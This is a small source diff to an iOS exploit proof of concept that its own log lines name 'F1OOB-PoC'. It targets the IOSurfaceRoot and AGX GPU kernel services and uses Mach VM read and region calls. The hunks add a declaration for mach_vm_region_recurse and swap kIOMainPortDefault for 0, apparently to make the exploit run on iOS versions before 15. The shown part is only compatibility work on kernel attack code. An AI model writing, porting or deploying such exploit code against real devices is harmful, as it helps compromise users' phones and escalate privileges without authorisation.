@@ -131,6 +131,10 @@ extern kern_return_t mach_vm_read_overwrite(vm_map_t target_task,
     mach_vm_address_t address, mach_vm_size_t size,
     mach_vm_address_t data, mach_vm_size_t *outsize);
 
+extern kern_return_t mach_vm_region_recurse(vm_map_t target_task,
+    mach_vm_address_t *address, mach_vm_size_t *size, natural_t *nesting_depth,
+    vm_region_recurse_info_t info, mach_msg_type_number_t *infoCnt);
+
 static NSString *gDir;
 static NSString *gLogPath;
 static NSMutableString *gLog;
@@ -332,7 +336,7 @@ static uint64_t agx_map(uint32_t sid, uint64_t *span, io_connect_t *out_ac) {
         "AGXAcceleratorG16P",
     };
     for (size_t ai = 0; ai < sizeof(agx_names)/sizeof(agx_names[0]); ai++) {
-        agx = IOServiceGetMatchingService(kIOMainPortDefault,
+        agx = IOServiceGetMatchingService(0 /* kIOMainPortDefault (iOS 15+) replaced by 0 */,
                                           IOServiceMatching(agx_names[ai]));
         if (agx) {
             L(@"[AGX] service=%s", agx_names[ai]);
@@ -708,7 +712,7 @@ static void run(void) {
     L(@"=== F1OOB-PoC start ===");
     L(@"device=%s version=%s", un.machine, un.version);
 
-    io_service_t svc = IOServiceGetMatchingService(kIOMainPortDefault,
+    io_service_t svc = IOServiceGetMatchingService(0 /* kIOMainPortDefault (iOS 15+) replaced by 0 */,
                                                    IOServiceMatching("IOSurfaceRoot"));
     if (!svc) { L(@"[F1] no IOSurfaceRoot"); return; }
     io_connect_t conn = 0;
